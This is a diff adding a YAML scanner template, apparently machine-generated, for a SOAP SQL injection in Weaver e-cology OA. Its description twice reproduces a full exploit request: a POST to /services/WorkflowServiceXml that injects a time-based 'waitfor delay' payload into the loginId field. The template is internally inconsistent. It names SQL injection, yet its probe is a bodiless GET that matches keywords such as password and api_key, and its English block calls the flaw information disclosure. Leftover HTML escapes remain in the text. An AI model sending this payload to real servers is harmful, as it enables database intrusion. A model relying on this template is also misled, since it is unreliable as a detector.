@@ -1,0 +1,110 @@
+Id:
+VulnIde: 'vuln-Tss-4551'
+Name: '泛微oa_e-cology soap注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/services/WorkflowServiceXml'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】泛微oa_e-cology soap注入
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST http://XXX.XXX.XXX.XXX:8181/services/WorkflowServiceXml HTTP/1.1
+  Host: XXX.XXX.XXX.XXX:8181
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+  Content-Type: text/xml;charset=UTF-8
+  Content-Length: 367
+  <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:web="webservices.services.weaver.com.cn">
+   <soapenv:Header/>
+   <soapenv:Body>
+   <web:getUserId>
+   <web:string>loginId = ? waitfor delay '0:0:5' -- </web:string>
+   <web:string>zhangsan</web:string>
+   </web:getUserId>
+   </soapenv:Body>
+  </soapenv:Envelope>%3C/pre%3E
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-4652）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104652
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微oa_e-cology soap注入
+    Description: |
+      【语料描述】泛微oa_e-cology soap注入
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST http://XXX.XXX.XXX.XXX:8181/services/WorkflowServiceXml HTTP/1.1
+      Host: XXX.XXX.XXX.XXX:8181
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      Content-Type: text/xml;charset=UTF-8
+      Content-Length: 367
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:web="webservices.services.weaver.com.cn">
+       <soapenv:Header/>
+       <soapenv:Body>
+       <web:getUserId>
+       <web:string>loginId = ? waitfor delay '0:0:5' -- </web:string>
+       <web:string>zhangsan</web:string>
+       </web:getUserId>
+       </soapenv:Body>
+      </soapenv:Envelope>%3C/pre%3E
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-4652）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-4652)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-4652). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
